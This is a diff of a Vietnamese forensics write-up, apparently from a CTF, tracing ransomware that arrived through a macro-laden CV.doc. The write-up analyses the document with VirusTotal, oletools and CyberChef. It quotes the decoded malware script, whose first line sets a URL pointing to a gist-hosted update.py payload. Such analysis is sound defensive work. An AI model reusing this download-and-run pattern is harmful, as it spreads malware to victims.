@@ -5,10 +5,14 @@ Có thể thấy rằng các tệp trong thư mục 'Importance' đã bị mã h
 ![](./assets/20261213184633.png)
 
 
+
+
 Từ đó, ta có thể kết luận rằng người dùng đã bị nhiễm mã độc mã hóa dữ liệu.
-Kiểm tra thư mục Desktop, ta thấy một tệp có vẻ là hồ sơ, với CV đính kèm ở cuối.
+Kiểm tra thư mục Desktop, ta thấy một tệp có vẻ là hồ sơ được gửi, với CV đính kèm ở cuối.
 
 ![](./assets/1.png)
+
+
 
 Đọc tệp đó ta tìm được mật khẩu để giải nén file ZIP và Content-Transfer-Encoding: base64
 
@@ -18,15 +22,21 @@ Vì vậy ta chép dữ liệu vào một tệp, giải mã base64 rồi giải 
 
 ![](./assets/20261213191818.png)
 
+
+
 Có vẻ người dùng đã bị nhiễm mã độc sau khi nhấn “Enable Content” trong file CV.doc.
 
 Ta dùng VirusTotal để xác định loại mã độc trong file đó:
 
 ![](./assets/20261213192229.png)
 
+
+
 Từ đây ta tìm kiếm trên google về 'downloader.heur2/w97m'
 
 ![](./assets/20261213192342.png)
+
+
 
 Đây là một loại mã độc trong macro của file DOC. Tìm hiểu thêm trên google, ta có thể dùng oletools toolkit để phân tích các loại file này.
 
@@ -37,9 +47,13 @@ Lệnh này lấy code từ 'https://gist.githubusercontent.com/erin2483921/2236
 
 ![](./assets/20261213193255.png)
 
+
+
 Sử dụng cyberchef để giải mã, ta tìm được script của mã độc
 
 ![](./assets/20261213193348.png)
+
+
 
 ``` python
 $url = 'https://gist.githubusercontent.com/erin2483921/b088f0ed0f7e366f76565290fb7576de/raw/update.py'
